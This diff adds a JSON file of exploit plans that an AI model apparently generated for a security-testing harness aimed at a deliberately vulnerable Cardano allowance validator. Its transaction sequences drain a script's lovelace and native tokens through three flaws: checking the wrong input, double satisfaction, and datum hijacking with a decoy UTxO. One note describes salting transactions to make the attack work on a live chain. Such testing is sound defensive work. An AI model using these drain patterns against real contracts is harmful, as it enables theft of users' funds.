@@ -1,0 +1,805 @@
+[
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/unchecked_inputs/unchecked-inputs/1",
+      "category": "unchecked-inputs",
+      "validator": "vulnerable/unchecked_inputs",
+      "location": {
+        "file": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+        "startLine": 21,
+        "endLine": 24,
+        "excerpt": "    expect Some(checked) = list.find(\n      tx.inputs,\n      fn(input) { input.output.address == own.output.address },\n    )"
+      },
+      "explanation": "The validator uses the first input at the same address (list.find) as `checked` instead of the input being spent (`own`). With several inputs from this script, every run can validate against the first one, not its own. An attacker could spend a large UTxO along with a small first UTxO. The output then only has to preserve the small UTxO's value minus the limit, so the larger UTxO can be drained. The `own` input is not used in the checks.",
+      "conditions": [
+        "Transaction spends at least two UTxOs at the script address",
+        "The attacker holds the spender key for the datum of the UTxO being drained",
+        "The first input by ordering has a lower value than the target input"
+      ],
+      "origin": "researcher",
+      "confidence": "high"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5-5",
+    "generatedAt": "2026-12-11T18:40:18.067Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Drain large allowance UTxO by piggybacking on a cheaper first input at the same address",
+          "description": "The validator picks `checked` as the first input in tx.inputs whose address matches, instead of using `own` (the input actually being validated). By spending two script UTxOs together, each with its own AllowanceDatum but the SAME spender and limit, the 'preserve at least value - limit' check gets evaluated against the smaller UTxO's value for BOTH inputs. A single output that merely satisfies the smaller UTxO's threshold therefore also satisfies the large UTxO's own check, letting the attacker withdraw almost the entire large UTxO while only returning the minimal amount required by the small one.",
+          "property": "A UTxO's own value/datum must bound what can be withdrawn when it is spent; spending it together with other same-address UTxOs must not let its limit be evaluated against a different UTxO's value.",
+          "params": [],
+          "tokens": [],
+          "control": [
+            {
+              "label": "control_lock",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_lock",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(user), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "control_withdraw",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "control_lock",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_remainder",
+                  "to": "script",
+                  "lovelace": 8000000,
+                  "datum": "con0(keyHash(user), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "setup_locks",
+              "payer": "attacker",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "small_lock",
+                  "to": "script",
+                  "lovelace": 3000000,
+                  "datum": "con0(keyHash(attacker), int(1000000))",
+                  "tokens": []
+                },
+                {
+                  "label": "large_lock",
+                  "to": "script",
+                  "lovelace": 50000000,
+                  "datum": "con0(keyHash(attacker), int(1000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "drain",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "small_lock",
+                  "redeemer": "int(0)"
+                },
+                {
+                  "utxo": "large_lock",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "leftover",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(1000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "small_lock",
+              "large_lock"
+            ],
+            "netOutOfScript": 10000000,
+            "paidTo": []
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": false,
+    "notes": "The crucial precondition (small_lock's outRef sorting before large_lock's in tx.inputs, since Cardano canonically orders inputs by TxId#index) is not something the plan can force directly — it depends on the hashes of the setup transaction's own inputs, which are opaque to this planner. I used identical spender/limit values on both locked UTxOs so that whichever of the two ends up as `checked`, the single `leftover` output (2,000,000 ADA-lovelace, equal to small_lock.value - limit) satisfies the preservation check for both script invocations (one for small_lock as `own`, one for large_lock as `own`) regardless of which one list.find actually returns — this sidesteps the ordering uncertainty while still only returning the minimal amount dictated by the smaller UTxO, draining ~51,000,000 lovelace net from the script that honest per-UTxO accounting (limit applied to its own value) would never have released from large_lock alone (its own honest ceiling would require leaving large_lock.value - limit = 49,000,000 in the output, not 2,000,000). The control transaction demonstrates the legitimate single-input withdrawal path is accepted by the same validator logic. If the devnet's input ordering happens to put large_lock first, the exploit still functions identically because both datums/limits are equal, so the result is order-independent in this construction — this also doubles as a test of the raw 'wrong input used for the check' flaw itself, since even in the proper-ownership case the bug is exposed by any multi-UTxO spend at this address.",
+    "usage": [
+      {
+        "input_tokens": 4,
+        "cache_creation_input_tokens": 3656,
+        "cache_read_input_tokens": 9447,
+        "output_tokens": 5241,
+        "output_tokens_details": {
+          "thinking_tokens": 3487
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 3656,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 4895,
+            "cache_read_input_tokens": 4711,
+            "cache_creation_input_tokens": 1869,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 1869
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.0772754
+      }
+    ]
+  },
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/unchecked_inputs/double-satisfaction/2",
+      "category": "double-satisfaction",
+      "validator": "vulnerable/unchecked_inputs",
+      "location": {
+        "file": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+        "startLine": 26,
+        "endLine": 31,
+        "excerpt": "      tx.outputs,\n      fn(output) {\n        output.address == checked.output.address && output.datum == checked.output.datum && lovelace_of(\n          output.value,\n        ) >= lovelace_of(checked.output.value) - allowance.limit\n      },"
+      },
+      "explanation": "The check is `list.any` over outputs for one that matches address, datum and a minimum lovelace. It is not tied to a specific input. One continuing output can satisfy the runs for several script inputs, so the value of the other inputs is not preserved. Because all inputs at the address share the same `checked`, a single output covers all of them.",
+      "conditions": [
+        "Several script UTxOs with identical datum are spent in one transaction",
+        "Attacker controls the spender of each spent UTxO"
+      ],
+      "origin": "researcher",
+      "confidence": "medium"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5-5",
+    "generatedAt": "2026-12-11T18:40:23.686Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Double satisfaction via shared continuing-output check on identical-datum allowance UTxOs",
+          "description": "The validator finds the *first* other script input with the same address ('checked') and only requires that SOME output in the transaction matches that input's address/datum with at least checked.value - limit lovelace. When two script UTxOs share the same datum (same spender/limit) are spent together, a single continuing output satisfies the predicate for both inputs, since 'checked' resolves to the same input for both validator runs. This lets the allowed spender drain the second UTxO entirely while only returning the minimally-required change implied by the first.",
+          "property": "Each spent script input's value must be preserved (minus its own allowance limit) by a dedicated matching continuing output; one output must not be able to cover the drawdown of multiple inputs.",
+          "params": [],
+          "tokens": [],
+          "control": [
+            {
+              "label": "lock_control",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "lock_control",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(attacker), int(3000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "withdraw_control",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "lock_control",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "lock_control_change",
+                  "to": "script",
+                  "lovelace": 7000000,
+                  "datum": "con0(keyHash(attacker), int(3000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "lock1",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "lock1",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(attacker), int(8000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "lock2",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "lock2",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(attacker), int(8000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "drain",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "lock1",
+                  "redeemer": "int(0)"
+                },
+                {
+                  "utxo": "lock2",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "drain_change",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(8000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "lock1",
+              "lock2"
+            ],
+            "netOutOfScript": 15000000,
+            "paidTo": [
+              {
+                "actor": "user",
+                "lessThan": 2000000
+              }
+            ]
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": false,
+    "notes": "The honest 'control' sequence spends a single script UTxO with a dedicated continuing output (standard allowance drawdown) and must be accepted on its own, independent chain of UTxOs from the attack. The attack locks two script UTxOs for the user with an identical AllowanceDatum (same spender=attacker, same limit) — a realistic situation if the user grants the same spending allowance to the same party across multiple deposits. In the single attack transaction, both inputs are spent together; the validator's `find_input`-based `checked` resolves to the same input (the first one with a matching address) for both input-validation runs, so a single continuing output computed against only `checked`'s value satisfies `list.any` for both runs. The attacker thus only returns `checked.value - limit` once (2,000,000 lovelace) while consuming 20,000,000 lovelace of script value, netting ~18,000,000 lovelace out of the script versus the ~3,000,000 lovelace a single honest withdrawal nets in the control case. netOutOfScript threshold (15,000,000) and paidTo(user < 2,000,000) are only reachable because the second input's value was never independently preserved — exactly the double-satisfaction bug. Redeemer is `Data`-typed and unused by the validator logic shown, so a placeholder `int(0)` is used for all spends.",
+    "usage": [
+      {
+        "input_tokens": 4,
+        "cache_creation_input_tokens": 3638,
+        "cache_read_input_tokens": 9447,
+        "output_tokens": 4075,
+        "output_tokens_details": {
+          "thinking_tokens": 2325
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 3638,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 3700,
+            "cache_read_input_tokens": 4711,
+            "cache_creation_input_tokens": 1860,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 1860
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.0859874
+      }
+    ]
+  },
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/unchecked_inputs/datum-hijacking/3",
+      "category": "datum-hijacking",
+      "validator": "vulnerable/unchecked_inputs",
+      "location": {
+        "file": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+        "startLine": 28,
+        "endLine": 30,
+        "excerpt": "        output.address == checked.output.address && output.datum == checked.output.datum && lovelace_of(\n          output.value,\n        ) >= lovelace_of(checked.output.value) - allowance.limit"
+      },
+      "explanation": "The datum comparison is against `checked`, not against `own`. If `checked` is a different UTxO, the continuing output's datum is not tied to the spent one. Only lovelace is checked, so native assets can be taken out of the script. A negative or very large `limit` in a datum created by anyone is not bounded either.",
+      "conditions": [
+        "Spent UTxO carries native assets or a datum different from the first input at the address",
+        "Attacker is the spender"
+      ],
+      "origin": "researcher",
+      "confidence": "low"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/unchecked_inputs.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5-5",
+    "generatedAt": "2026-12-11T18:41:42.364Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Datum-hijacking via a second script input to drain assets and lovelace",
+          "description": "The validator checks the continuing output against `checked` (the first tx input at the script address) instead of against `own` (the input actually being validated). By including a cheap, attacker-forged second UTxO at the same script address with a huge `limit`, the attacker makes `checked` resolve to that decoy for the victim's real input, so the real (valuable) input's required continuing output collapses to the decoy's trivial requirement. One tiny output back to the script then satisfies both consumed inputs, letting the attacker walk away with the victim's lovelace and native assets.",
+          "property": "Continuing-output integrity: the value/datum owed back to the script for a spent allowance UTxO must be tied to that same UTxO, not to an unrelated one at the same address.",
+          "params": [],
+          "tokens": [
+            {
+              "label": "gold",
+              "name": "GOLD"
+            }
+          ],
+          "control": [
+            {
+              "label": "control_lock",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_lock",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(admin), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "control_spend",
+              "payer": "admin",
+              "spend": [
+                {
+                  "utxo": "control_lock",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_spend_out",
+                  "to": "script",
+                  "lovelace": 8000000,
+                  "datum": "con0(keyHash(admin), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "fund_gold",
+              "payer": "admin",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [
+                "gold"
+              ],
+              "outputs": [
+                {
+                  "label": "fund_gold",
+                  "to": "user",
+                  "lovelace": 2000000,
+                  "tokens": [
+                    "gold"
+                  ]
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            },
+            {
+              "label": "victim_lock",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "fund_gold"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "victim_lock",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(attacker), int(0))",
+                  "tokens": [
+                    "gold"
+                  ]
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "decoy_lock",
+              "payer": "attacker",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "decoy_lock",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(1000000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "attack1",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "decoy_lock",
+                  "redeemer": "int(0)"
+                },
+                {
+                  "utxo": "victim_lock",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "attack_out",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(1000000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "victim_lock",
+              "decoy_lock"
+            ],
+            "netOutOfScript": 8000000,
+            "paidTo": [
+              {
+                "actor": "user",
+                "lessThan": 1
+              }
+            ]
+          }
+        },
+        "problems": []
+      },
+      {
+        "plan": {
+          "title": "Single-tx variant forcing checked-order via explicit two-input spend",
+          "description": "Same hijacking idea but structured so the decoy UTxO is the cheaper, smaller-value input listed first, maximizing the chance that on-chain input ordering (canonical by output reference) places it before the victim's input so that `list.find` resolves `checked` to the decoy during the victim input's script evaluation. This is a fallback in case transaction-level input ordering in the first plan does not land as intended.",
+          "property": "Continuing-output integrity: the value/datum owed back to the script for a spent allowance UTxO must be tied to that same UTxO, not to an unrelated one at the same address.",
+          "params": [],
+          "tokens": [
+            {
+              "label": "gold2",
+              "name": "GOLD2"
+            }
+          ],
+          "control": [
+            {
+              "label": "control_lock2",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_lock2",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(admin), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "control_spend2",
+              "payer": "admin",
+              "spend": [
+                {
+                  "utxo": "control_lock2",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_spend_out2",
+                  "to": "script",
+                  "lovelace": 8000000,
+                  "datum": "con0(keyHash(admin), int(2000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "fund_gold2",
+              "payer": "admin",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [
+                "gold2"
+              ],
+              "outputs": [
+                {
+                  "label": "fund_gold2",
+                  "to": "user",
+                  "lovelace": 2000000,
+                  "tokens": [
+                    "gold2"
+                  ]
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            },
+            {
+              "label": "decoy_lock2",
+              "payer": "attacker",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "decoy_lock2",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(1000000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            },
+            {
+              "label": "victim_lock2",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "fund_gold2"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "victim_lock2",
+                  "to": "script",
+                  "lovelace": 15000000,
+                  "datum": "con0(keyHash(attacker), int(0))",
+                  "tokens": [
+                    "gold2"
+                  ]
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "attack2",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "decoy_lock2",
+                  "redeemer": "int(0)"
+                },
+                {
+                  "utxo": "victim_lock2",
+                  "redeemer": "int(0)"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "attack_out2",
+                  "to": "script",
+                  "lovelace": 2000000,
+                  "datum": "con0(keyHash(attacker), int(1000000000))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "victim_lock2",
+              "decoy_lock2"
+            ],
+            "netOutOfScript": 13000000,
+            "paidTo": [
+              {
+                "actor": "user",
+                "lessThan": 1
+              }
+            ]
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": false,
+    "notes": "Both plans exploit the same bug: `checked` is found by scanning tx.inputs for the first one at the script's own address, independent of which input (`own`) is actually being validated. By co-spending a cheap attacker-made UTxO (huge `limit`, tiny value, no native assets) alongside the victim's valuable allowance UTxO in one transaction, the victim input's validation can be satisfied by a continuing output that only needs to match the decoy's (trivial) requirement, while the victim's real lovelace and the `gold`/`gold2` native token are not returned to the script at all and end up with the attacker.\n\nCaveat: `checked = list.find(tx.inputs, ...)` depends on the ledger's canonical ordering of tx.inputs (by output reference), which this plan cannot fully dictate ahead of time since UTxO ids depend on transaction hashes not known until construction. I listed the decoy input first in the `spend` array hoping the builder preserves or that canonical ordering favors the decoy; plan 2 uses a larger victim value and reversed setup-creation order as a fallback in case ordering behaves differently. If the Transaction Builder exposes explicit control over on-chain input ordering, prefer whichever arrangement makes the decoy's output reference sort first. If neither ordering can be forced, this is the fundamental limitation of testing an ordering-dependent exploit in this harness, and should be reported as such (the bug is real and exploitable on real Cardano nodes by iterating/salting the decoy-creating transaction until its OutputReference sorts first, something an attacker fully controls off-chain by just trying repeatedly, but which this plan cannot pre-select deterministically).\n\nThe native asset (`gold`) leaving the script untracked by the `lovelace_of`-only check is the core of the hijack: even if ordering makes `checked == own` sometimes, any tx where it doesn't is a full break, and repeated attempts (or multiple decoys covering both possible orderings) make the attack practical on a live chain.",
+    "usage": [
+      {
+        "input_tokens": 6,
+        "cache_creation_input_tokens": 15953,
+        "cache_read_input_tokens": 16702,
+        "output_tokens": 13540,
+        "output_tokens_details": {
+          "thinking_tokens": 7026
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 15953,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 3211,
+            "cache_read_input_tokens": 7255,
+            "cache_creation_input_tokens": 12381,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 12381
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.2137404
+      }
+    ]
+  }
+]
